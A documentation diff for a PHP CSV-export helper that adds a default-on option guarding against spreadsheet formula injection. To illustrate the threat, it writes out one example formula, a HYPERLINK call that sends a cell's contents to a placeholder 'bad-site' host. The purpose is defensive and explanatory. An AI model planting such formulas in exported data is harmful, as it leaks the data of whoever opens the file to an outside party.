@@ -289,7 +289,8 @@ function arrayToCSVFile(
     $download = true,
     $delimiter = ',',
     $enclosure = '"',
-    $escape = '\\'
+    $escape = '',
+    bool $escapeFormulas = true
 ): bool
 ```
 
@@ -302,7 +303,8 @@ function arrayToCSVFile(
 | `$download` | `bool` | `true` to download in browser, `false` to save to server storage. |
 | `$delimiter` | `string` | Delimiter character (default: `','`). |
 | `$enclosure` | `string` | Enclosure character (default: `'"'`). |
-| `$escape` | `string` | Escape character (default: `'\\'`). |
+| `$escape` | `string` | Escape character (default: none, as in the RFC 4180 standard). |
+| `$escapeFormulas` | `bool` | `true` (default) neutralizes texts a spreadsheet would run as a formula. |
 
 #### Usage Example
 
@@ -317,6 +319,14 @@ $products = [
 // Direct browser download as Excel-compatible CSV
 arrayToCSVFile($products, 'products_catalog.csv');
 ```
+
+#### Formulas hidden in the data
+
+A CSV can't tell a text from a formula. If someone saves `=HYPERLINK("http://bad-site/?d="&A2,"View")` in a text field, the formula comes alive on the computer of whoever exports and opens the file. That is why `arrayToCSVFile()` puts an apostrophe before texts that start with `=`, `+`, `-` or `@`: Excel shows them as text, apostrophe included. Signed numbers, amounts and phone numbers (`-5.20`, `+52 55 1234`) don't change.
+
+- If a program will read the file, not a person, turn it off with `escapeFormulas: false` so texts come out identical.
+- If you build a CSV on your own, use `csvSafeCell($value)` on each cell.
+- `.xlsx` files (`arrayToXLSXFile()`, `htmlToXLSXFile()` and the export buttons) don't have this problem: every text is written marked as text, never as a formula.
 
 ---
 
